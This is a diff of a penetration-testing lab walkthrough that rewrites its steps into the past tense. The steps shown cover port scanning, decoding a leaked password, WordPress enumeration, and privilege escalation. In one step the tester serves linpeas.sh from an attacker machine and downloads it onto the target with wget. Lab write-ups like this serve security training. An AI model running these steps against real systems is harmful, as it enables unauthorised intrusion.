@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.249.78
@@ -16,7 +16,7 @@ Open ports discovered:
     - `http://192.168.249.78/mybackup.txt`
     - `http://192.168.249.78/wordpress/`
 
-Browse to `http://192.168.249.78/mybackup.txt` to find a Base32-encoded string:
+Browsed to `http://192.168.249.78/mybackup.txt` to find a Base32-encoded string:
 
 ```
 JEQGQYLWMUQHI3ZANNSWK4BAORUGS4ZAOBQXG43XN5ZGIIDTN5WWK53IMVZGKIDTMFTGK3DZEBRGKY3BOVZWKICJEBRWC3RHOQQHEZLNMVWWEZLSEBUXIORAN5YGK3TTMVZWC3LF
@@ -30,7 +30,7 @@ I have to keep this password somewhere safely because I can't remember it: opens
 
 The decoded password `opensesame` is a potential credential.
 
-Run `wpscan` against the WordPress site at `http://192.168.249.78/wordpress/` to enumerate users and plugins:
+Ran `wpscan` against the WordPress site at `http://192.168.249.78/wordpress/` to enumerate users and plugins:
 
 ```
 [+] WordPress version 5.4.2 identified (Insecure, released on 2020-06-10).
@@ -134,7 +134,7 @@ b44f4c6ab0a66a94953b955761324345
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target for enumeration. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target for enumeration. On the attacking machine, start a Python HTTP server:
 
 ```
 python3 -m http.server 9001
@@ -150,7 +150,7 @@ www-data@lab-pg-20-ubuntu20-sosimple1-245-199:/tmp$ which wget
 www-data@lab-pg-20-ubuntu20-sosimple1-245-199:/tmp$ wget http://192.168.45.189:9001/linux/enum/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-20-ubuntu20-sosimple1-245-199:/tmp$ chmod +x linpeas.sh
@@ -260,7 +260,7 @@ max@lab-pg-20-ubuntu20-sosimple1-245-199:~$ whoami
 max
 ```
 
-Check sudo privileges for the `max` user:
+Checked sudo privileges for the `max` user:
 
 ```
 sudo -l
@@ -290,7 +290,7 @@ steven@lab-pg-20-ubuntu20-sosimple1-245-199:/$ whoami
 steven
 ```
 
-Check sudo privileges for the `steven` user:
+Checked sudo privileges for the `steven` user:
 
 ```
 steven@lab-pg-20-ubuntu20-sosimple1-245-199:/$ sudo -l
